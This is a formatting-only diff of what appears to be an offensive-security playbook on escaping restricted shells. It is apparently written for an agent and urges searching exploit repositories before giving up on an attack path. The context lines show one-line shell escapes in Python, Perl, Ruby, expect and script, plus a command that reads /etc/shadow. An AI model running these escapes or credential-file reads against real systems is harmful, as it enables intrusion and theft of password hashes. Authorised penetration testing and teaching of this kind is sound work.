@@ -8,7 +8,6 @@ description: >-
 
 > **Before concluding a path is impossible, search first: web search, writeups, PoC/exploit repos, CVE/NVD, vendor docs — and your own knowledge of the technology. Record what you searched and what you found; only then may a hypothesis be deferred or killed.**
 
-
 ## 0. RELATED ROUTING
 
 Before going deep, consider loading:
@@ -56,7 +55,7 @@ ed
 ### 1.3 Language Interpreter Escape
 
 | Interpreter | Command |
-|---|---|
+| --- | --- |
 | Python | `python3 -c 'import pty; pty.spawn("/bin/bash")'` |
 | Perl | `perl -e 'exec "/bin/bash";'` |
 | Ruby | `ruby -e 'exec "/bin/bash"'` |
@@ -89,7 +88,7 @@ git diff /dev/null /etc/shadow
 ### 1.5 Other Escapes
 
 | Method | Command |
-|---|---|
+| --- | --- |
 | `expect` | `expect -c 'spawn /bin/bash; interact'` |
 | `script` | `script -qc /bin/bash /dev/null` |
 | `rlwrap` | `rlwrap /bin/bash` |
